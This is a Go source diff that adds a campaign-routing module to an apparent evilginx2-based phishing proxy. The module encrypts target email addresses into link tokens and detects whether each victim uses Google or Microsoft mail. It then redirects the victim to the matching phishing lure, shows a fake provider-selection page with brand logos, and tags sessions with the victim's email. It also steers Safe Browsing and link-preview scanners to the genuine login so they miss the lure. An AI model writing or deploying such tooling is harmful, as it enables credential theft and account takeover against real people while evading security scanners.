@@ -1,0 +1,576 @@
+package core
+
+import (
+	"context"
+	"crypto/aes"
+	"crypto/cipher"
+	"crypto/rand"
+	"crypto/sha256"
+	"encoding/base64"
+	"encoding/json"
+	"fmt"
+	"html"
+	"net"
+	"net/http"
+	"net/url"
+	"sort"
+	"strings"
+	"sync"
+	"time"
+
+	"github.com/kgretzky/evilginx2/log"
+)
+
+const campaignCookieName = "__bitm_campaign"
+
+// campaignTokenPayload is encrypted with AES-256-GCM before it ever reaches a
+// URL. The plaintext email is only decrypted server-side.
+type campaignTokenPayload struct {
+	Email string `json:"e"`
+	Slug  string `json:"c"`
+	Exp   int64  `json:"x"`
+}
+
+func campaignKey(secret string) [32]byte {
+	return sha256.Sum256([]byte(secret))
+}
+
+func normalizeCampaignEmail(email string) (string, error) {
+	email = strings.ToLower(strings.TrimSpace(email))
+	if email == "" || len(email) > 320 || strings.ContainsAny(email, " \t\r\n<>") {
+		return "", fmt.Errorf("invalid email")
+	}
+	at := strings.LastIndexByte(email, '@')
+	if at <= 0 || at == len(email)-1 {
+		return "", fmt.Errorf("invalid email")
+	}
+	dom := email[at+1:]
+	if !strings.Contains(dom, ".") || strings.HasPrefix(dom, ".") || strings.HasSuffix(dom, ".") {
+		return "", fmt.Errorf("invalid email")
+	}
+	return email, nil
+}
+
+// EncodeCampaignToken encrypts {email, campaign slug, expiry} into compact
+// base64url text. Email and campaign are authenticated by GCM; any tampering or
+// expiry fails closed.
+func EncodeCampaignToken(secret string, cp *Campaign, email string, now time.Time) (string, int64, error) {
+	if secret == "" || cp == nil {
+		return "", 0, fmt.Errorf("campaign not configured")
+	}
+	email, err := normalizeCampaignEmail(email)
+	if err != nil {
+		return "", 0, err
+	}
+	days := cp.ExpireDays
+	if days <= 0 {
+		days = 30
+	}
+	if days > 3650 {
+		days = 3650
+	}
+	exp := now.Add(time.Duration(days) * 24 * time.Hour).Unix()
+	payload, err := json.Marshal(campaignTokenPayload{Email: email, Slug: cp.Slug, Exp: exp})
+	if err != nil {
+		return "", 0, err
+	}
+	key := campaignKey(secret)
+	block, err := aes.NewCipher(key[:])
+	if err != nil {
+		return "", 0, err
+	}
+	gcm, err := cipher.NewGCM(block)
+	if err != nil {
+		return "", 0, err
+	}
+	nonce := make([]byte, gcm.NonceSize())
+	if _, err := rand.Read(nonce); err != nil {
+		return "", 0, err
+	}
+	sealed := gcm.Seal(nonce, nonce, payload, []byte("bitm-campaign-v1"))
+	return base64.RawURLEncoding.EncodeToString(sealed), exp, nil
+}
+
+func DecodeCampaignToken(secret, token string, now time.Time) (*campaignTokenPayload, error) {
+	if secret == "" || token == "" {
+		return nil, fmt.Errorf("missing token")
+	}
+	raw, err := base64.RawURLEncoding.DecodeString(token)
+	if err != nil {
+		return nil, fmt.Errorf("invalid token")
+	}
+	key := campaignKey(secret)
+	block, err := aes.NewCipher(key[:])
+	if err != nil {
+		return nil, err
+	}
+	gcm, err := cipher.NewGCM(block)
+	if err != nil {
+		return nil, err
+	}
+	if len(raw) < gcm.NonceSize()+gcm.Overhead() {
+		return nil, fmt.Errorf("invalid token")
+	}
+	plain, err := gcm.Open(nil, raw[:gcm.NonceSize()], raw[gcm.NonceSize():], []byte("bitm-campaign-v1"))
+	if err != nil {
+		return nil, fmt.Errorf("invalid token")
+	}
+	var p campaignTokenPayload
+	if err := json.Unmarshal(plain, &p); err != nil {
+		return nil, fmt.Errorf("invalid token")
+	}
+	if p.Email == "" || p.Slug == "" {
+		return nil, fmt.Errorf("invalid token")
+	}
+	if p.Exp > 0 && now.Unix() > p.Exp {
+		return nil, fmt.Errorf("expired token")
+	}
+	return &p, nil
+}
+
+func campaignEmailDomain(email string) string {
+	if at := strings.LastIndexByte(email, '@'); at >= 0 && at < len(email)-1 {
+		return strings.ToLower(strings.TrimSpace(email[at+1:]))
+	}
+	return ""
+}
+
+// Built-in domain map for the major consumer providers. Campaign.DomainMap can
+// override or extend it without a code change.
+func defaultCampaignProvider(domain string) string {
+	domain = strings.ToLower(strings.TrimPrefix(domain, "."))
+	switch domain {
+	case "gmail.com", "googlemail.com":
+		return "google"
+	case "outlook.com", "hotmail.com", "live.com", "msn.com", "passport.com":
+		return "microsoft"
+	}
+	return ""
+}
+
+var campaignLookupMX = func(ctx context.Context, name string) ([]*net.MX, error) {
+	return net.DefaultResolver.LookupMX(ctx, name)
+}
+
+type campaignMXCacheEntry struct {
+	provider string
+	until    time.Time
+}
+
+var campaignMXCache sync.Map // domain -> campaignMXCacheEntry
+
+func detectCampaignProviderFromMX(domain string) string {
+	domain = strings.ToLower(strings.TrimSpace(domain))
+	if domain == "" {
+		return ""
+	}
+	if v, ok := campaignMXCache.Load(domain); ok {
+		if e, ok := v.(campaignMXCacheEntry); ok && time.Now().Before(e.until) {
+			return e.provider
+		}
+	}
+	ctx, cancel := context.WithTimeout(context.Background(), 1500*time.Millisecond)
+	defer cancel()
+	provider := ""
+	if mxs, err := campaignLookupMX(ctx, domain); err == nil {
+		for _, mx := range mxs {
+			h := strings.ToLower(strings.TrimSuffix(mx.Host, "."))
+			if strings.HasSuffix(h, ".google.com") || h == "google.com" ||
+				strings.HasSuffix(h, ".googlemail.com") || h == "googlemail.com" {
+				provider = "google"
+				break
+			}
+			if strings.HasSuffix(h, ".protection.outlook.com") || h == "protection.outlook.com" ||
+				strings.HasSuffix(h, ".outlook.com") || h == "outlook.com" {
+				provider = "microsoft"
+				break
+			}
+		}
+	}
+	campaignMXCache.Store(domain, campaignMXCacheEntry{provider: provider, until: time.Now().Add(6 * time.Hour)})
+	return provider
+}
+
+func campaignProviderFor(cp *Campaign, email string) string {
+	if cp == nil || email == "" {
+		return ""
+	}
+	dom := campaignEmailDomain(email)
+	if dom == "" {
+		return ""
+	}
+	if p, ok := cp.DomainMap[dom]; ok && p != "" {
+		return p
+	}
+	if p := defaultCampaignProvider(dom); p != "" {
+		return p
+	}
+	if cp.MXLookup {
+		return detectCampaignProviderFromMX(dom)
+	}
+	return ""
+}
+
+func campaignProviderAvailable(cp *Campaign, provider string) bool {
+	if cp == nil || provider == "" {
+		return false
+	}
+	if _, ok := cp.Providers[provider]; ok {
+		return true
+	}
+	aliases := map[string][]string{
+		"google":    {"google", "gmail"},
+		"gmail":     {"google", "gmail"},
+		"microsoft": {"microsoft", "microsoft-consumer", "outlook", "msoft"},
+		"outlook":   {"microsoft", "microsoft-consumer", "outlook", "msoft"},
+	}
+	for _, alt := range aliases[strings.ToLower(provider)] {
+		if _, ok := cp.Providers[alt]; ok {
+			return true
+		}
+	}
+	return false
+}
+
+func campaignProviderKey(cp *Campaign, provider string) string {
+	if cp == nil || provider == "" {
+		return ""
+	}
+	if _, ok := cp.Providers[provider]; ok {
+		return provider
+	}
+	aliases := map[string][]string{
+		"google":    {"google", "gmail"},
+		"gmail":     {"google", "gmail"},
+		"microsoft": {"microsoft", "microsoft-consumer", "outlook", "msoft"},
+		"outlook":   {"microsoft", "microsoft-consumer", "outlook", "msoft"},
+	}
+	for _, alt := range aliases[strings.ToLower(provider)] {
+		if _, ok := cp.Providers[alt]; ok {
+			return alt
+		}
+	}
+	return ""
+}
+
+func campaignProviderLabel(key string, p CampaignProvider) string {
+	if strings.TrimSpace(p.Label) != "" {
+		return p.Label
+	}
+	switch strings.ToLower(key) {
+	case "google", "gmail":
+		return "Google"
+	case "microsoft", "microsoft-consumer", "outlook", "msoft":
+		return "Microsoft"
+	case "microsoft-work", "microsoft365", "office365":
+		return "Microsoft 365"
+	default:
+		if key == "" {
+			return "Continue"
+		}
+		return strings.ToUpper(key[:1]) + key[1:]
+	}
+}
+
+func campaignProviderIcon(key string) string {
+	switch strings.ToLower(key) {
+	case "google", "gmail":
+		return `<svg viewBox="0 0 48 48" width="24" height="24" aria-hidden="true"><path fill="#4285F4" d="M45.1 24.5c0-1.6-.1-2.8-.4-4H24v7.6h12.1c-.2 2-1.5 5-4.4 7l6.7 5.2c4-3.7 6.7-9.2 6.7-15.8z"/><path fill="#34A853" d="M24 46c6 0 11.1-2 14.8-5.4l-6.7-5.2c-1.9 1.3-4.4 2.2-8.1 2.2-6.3 0-11.6-4.2-13.5-9.9l-7 5.4C6.9 41 14.8 46 24 46z"/><path fill="#FBBC05" d="M10.5 27.7A13.6 13.6 0 019.7 24c0-1.3.2-2.5.7-3.7l-7-5.4A22 22 0 002 24c0 3.5.8 6.9 2.4 9.8z"/><path fill="#EA4335" d="M24 10.3c3.5 0 6.6 1.2 9 3.5l6-6C35.1 4.1 30 2 24 2 14.8 2 6.9 7 3.4 15.3l7 5.4C12.4 14.5 17.7 10.3 24 10.3z"/></svg>`
+	case "microsoft", "microsoft-consumer", "outlook", "msoft", "microsoft-work", "microsoft365", "office365":
+		return `<svg viewBox="0 0 23 23" width="24" height="24" aria-hidden="true"><rect x="1" y="1" width="10" height="10" fill="#f25022"/><rect x="12" y="1" width="10" height="10" fill="#7fba00"/><rect x="1" y="12" width="10" height="10" fill="#00a4ef"/><rect x="12" y="12" width="10" height="10" fill="#ffb900"/></svg>`
+	default:
+		initial := "?"
+		if key != "" {
+			initial = strings.ToUpper(key[:1])
+		}
+		return `<span class="pi">` + html.EscapeString(initial) + `</span>`
+	}
+}
+
+func campaignProviderButtons(cp *Campaign, token string) string {
+	order := append([]string(nil), cp.ProviderOrder...)
+	if len(order) == 0 {
+		for k := range cp.Providers {
+			if _, ok := cp.Providers[k]; ok {
+				order = append(order, k)
+			}
+		}
+		sort.Strings(order)
+	}
+	seen := map[string]bool{}
+	var b strings.Builder
+	for _, key := range order {
+		if seen[key] {
+			continue
+		}
+		p, ok := cp.Providers[key]
+		if !ok || strings.TrimSpace(p.URL) == "" {
+			continue
+		}
+		seen[key] = true
+		href := "/c/" + url.PathEscape(cp.Slug) + "?p=" + url.QueryEscape(key)
+		if token != "" {
+			href += "&t=" + url.QueryEscape(token)
+		}
+		b.WriteString(`<a class="provider" href="` + html.EscapeString(href) + `">` +
+			`<span class="pico">` + campaignProviderIcon(key) + `</span>` +
+			`<span class="plabel">` + html.EscapeString(campaignProviderLabel(key, p)) + `</span>` +
+			`<span class="parrow" aria-hidden="true">&#8250;</span></a>`)
+	}
+	if b.Len() == 0 {
+		return `<div class="pempty">No campaign providers are configured.</div>`
+	}
+	return b.String()
+}
+
+func appendCampaignQuery(raw, k, v string) string {
+	if strings.TrimSpace(raw) == "" || strings.TrimSpace(v) == "" {
+		return raw
+	}
+	u, err := url.Parse(raw)
+	if err != nil {
+		return raw
+	}
+	q := u.Query()
+	q.Set(k, v)
+	u.RawQuery = q.Encode()
+	return u.String()
+}
+
+func (p *HttpProxy) campaignBaseDomain() string {
+	if p == nil || p.cfg == nil {
+		return ""
+	}
+	return strings.ToLower(strings.TrimSpace(p.cfg.GetBaseDomain()))
+}
+
+func (p *HttpProxy) isCampaignHost(host string) bool {
+	base := p.campaignBaseDomain()
+	host = strings.ToLower(strings.TrimSpace(host))
+	return base != "" && host == "go."+base
+}
+
+func campaignClientIP(remoteAddr string) string {
+	if host, _, err := net.SplitHostPort(remoteAddr); err == nil {
+		return host
+	}
+	return remoteAddr
+}
+
+// serveCampaign resolves /c/<slug>, decrypts the recipient token, selects the
+// provider and hands off to that campaign destination (or the configurable
+// provider-selection fallback page).
+func (p *HttpProxy) serveCampaign(w http.ResponseWriter, r *http.Request) {
+	w.Header().Set("Cache-Control", "no-store")
+	w.Header().Set("X-Robots-Tag", "noindex, nofollow")
+	w.Header().Set("Referrer-Policy", "no-referrer")
+	if r.Method != http.MethodGet && r.Method != http.MethodHead {
+		http.Error(w, "method not allowed", http.StatusMethodNotAllowed)
+		return
+	}
+	if p == nil || p.cfg == nil {
+		http.NotFound(w, r)
+		return
+	}
+	path := strings.Trim(r.URL.Path, "/")
+	if !strings.HasPrefix(path, "c/") {
+		http.NotFound(w, r)
+		return
+	}
+	slug := strings.ToLower(strings.TrimSpace(strings.TrimPrefix(path, "c/")))
+	if slug == "" || strings.Contains(slug, "/") {
+		http.NotFound(w, r)
+		return
+	}
+	cp := p.cfg.GetCampaign(slug)
+	if cp == nil || !cp.Enabled {
+		http.NotFound(w, r)
+		return
+	}
+	// Keep Safe Browsing/link-preview bots on a clean redirect to the genuine
+	// login, exactly like the rest of the engine.
+	if p.isScannerRequest(r.UserAgent(), campaignClientIP(r.RemoteAddr)) {
+		dest := strings.TrimSpace(p.cfg.general.UnauthUrl)
+		if dest == "" {
+			for _, prov := range cp.Providers {
+				dest = strings.TrimSpace(prov.URL)
+				if dest != "" {
+					break
+				}
+			}
+		}
+		if dest != "" {
+			http.Redirect(w, r, dest, http.StatusFound)
+			return
+		}
+		http.NotFound(w, r)
+		return
+	}
+
+	token := strings.TrimSpace(r.URL.Query().Get("t"))
+	var payload *campaignTokenPayload
+	var tokenErr error
+	if token != "" {
+		payload, tokenErr = DecodeCampaignToken(p.cfg.GetCampaignSecret(), token, time.Now())
+		if tokenErr == nil && !strings.EqualFold(payload.Slug, cp.Slug) {
+			payload = nil
+			tokenErr = fmt.Errorf("wrong campaign")
+		}
+		if tokenErr != nil {
+			token = ""
+		}
+	}
+
+	// Provider selection from the fallback page wins when valid.
+	provider := strings.ToLower(strings.TrimSpace(r.URL.Query().Get("p")))
+	if provider != "" {
+		if key := campaignProviderKey(cp, provider); key != "" {
+			provider = key
+		} else {
+			provider = ""
+		}
+	}
+	if provider == "" && payload != nil {
+		if detected := campaignProviderFor(cp, payload.Email); detected != "" {
+			provider = campaignProviderKey(cp, detected)
+		}
+	}
+	if provider != "" {
+		if pv, ok := cp.Providers[provider]; ok {
+			target := strings.TrimSpace(pv.URL)
+			if u, err := url.Parse(target); err == nil && (u.Scheme == "https" || u.Scheme == "http") && u.Host != "" {
+				if token != "" {
+					target = appendCampaignQuery(target, "cid", token)
+					if base := p.campaignBaseDomain(); base != "" {
+						maxAge := 24 * 60 * 60
+						if payload != nil && payload.Exp > 0 {
+							if rem := int(payload.Exp - time.Now().Unix()); rem > 0 && rem < 365*24*60*60 {
+								maxAge = rem
+							}
+						}
+						http.SetCookie(w, &http.Cookie{
+							Name: campaignCookieName, Value: token, Path: "/", Domain: "." + base,
+							MaxAge: maxAge, Secure: true, HttpOnly: true, SameSite: http.SameSiteLaxMode,
+						})
+					}
+				}
+				http.Redirect(w, r, target, http.StatusFound)
+				return
+			}
+		}
+	}
+
+	// Unknown/unresolved provider: render the configurable fallback page.
+	tplSlug := strings.TrimSpace(cp.FallbackTemplate)
+	if tplSlug == "" {
+		tplSlug = "provider-router"
+	}
+	_, tmpl, err := GetRedirectTemplate(tplSlug)
+	if err != nil {
+		log.Error("campaign %s: fallback template %s: %v", cp.Slug, tplSlug, err)
+		http.Error(w, "campaign fallback unavailable", http.StatusInternalServerError)
+		return
+	}
+	rp := &RedirectPage{
+		Template: tplSlug,
+		Brand:    cp.FallbackBrand,
+		Title:    cp.FallbackTitle,
+		Subtitle: cp.FallbackSubtitle,
+		Accent:   cp.FallbackAccent,
+		Logo:     cp.FallbackLogo,
+		Button:   cp.FallbackButton,
+		Messages: cp.FallbackMessages,
+	}
+	page := applyTemplateVars(tmpl, rp)
+	page = strings.ReplaceAll(page, "__PROVIDERS__", campaignProviderButtons(cp, token))
+	name := firstNonEmpty(strings.TrimSpace(cp.Name), cp.Slug)
+	page = strings.ReplaceAll(page, "__CAMPAIGN_NAME__", html.EscapeString(name))
+	page = strings.ReplaceAll(page, "__DESTINATION__", "")
+	page = strings.ReplaceAll(page, "__DELAY__", "30")
+	w.Header().Set("Content-Type", "text/html; charset=utf-8")
+	_, _ = w.Write([]byte(page))
+}
+
+func redactCampaignParam(key, value string) string {
+	lk := strings.ToLower(key)
+	if strings.Contains(lk, "email") || strings.Contains(lk, "mail") || strings.Contains(lk, "token") ||
+		strings.Contains(lk, "pass") || strings.Contains(lk, "code") || strings.Contains(lk, "secret") {
+		return "<redacted>"
+	}
+	return value
+}
+
+func maskCampaignEmail(email string) string {
+	email = strings.TrimSpace(email)
+	at := strings.LastIndexByte(email, '@')
+	if at <= 0 {
+		if email == "" {
+			return ""
+		}
+		return "<redacted>"
+	}
+	local, dom := email[:at], email[at+1:]
+	if len(local) > 2 {
+		local = local[:2] + "***"
+	} else {
+		local = "***"
+	}
+	return local + "@" + dom
+}
+
+// campaignFromRequest extracts a valid opaque campaign token from the
+// first-party cookie or ?cid= and returns the associated lead/campaign.
+func (p *HttpProxy) campaignFromRequest(r *http.Request) (slug, email, token string) {
+	if p == nil || p.cfg == nil || r == nil {
+		return
+	}
+	candidates := make([]string, 0, 2)
+	if c, err := r.Cookie(campaignCookieName); err == nil && c.Value != "" {
+		candidates = append(candidates, c.Value)
+	}
+	if q := strings.TrimSpace(r.URL.Query().Get("cid")); q != "" {
+		candidates = append(candidates, q)
+	}
+	for _, candidate := range candidates {
+		payload, err := DecodeCampaignToken(p.cfg.GetCampaignSecret(), candidate, time.Now())
+		if err != nil {
+			continue
+		}
+		cp := p.cfg.GetCampaign(payload.Slug)
+		if cp == nil || !cp.Enabled {
+			continue
+		}
+		return payload.Slug, payload.Email, candidate
+	}
+	return
+}
+
+// attachCampaignToSession associates the decrypted recipient with the engine
+// session as operator metadata; it is never written to logs or URLs.
+func (p *HttpProxy) attachCampaignToSession(r *http.Request, s *Session) {
+	if s == nil {
+		return
+	}
+	slug, email, _ := p.campaignFromRequest(r)
+	if slug == "" {
+		return
+	}
+	s.SetCustom("campaign", slug)
+	if email != "" {
+		s.SetCustom("lead_email", email)
+	}
+}
+
+// LinkURL builds the public universal campaign URL for a campaign slug/token.
+func (p *HttpProxy) campaignLinkURL(cp *Campaign, token string) string {
+	base := p.campaignBaseDomain()
+	host := "go." + base
+	if base == "" {
+		host = "go.localhost"
+	}
+	u := "https://" + host + "/c/" + url.PathEscape(cp.Slug)
+	if token != "" {
+		u += "?t=" + url.QueryEscape(token)
+	}
+	return u
+}
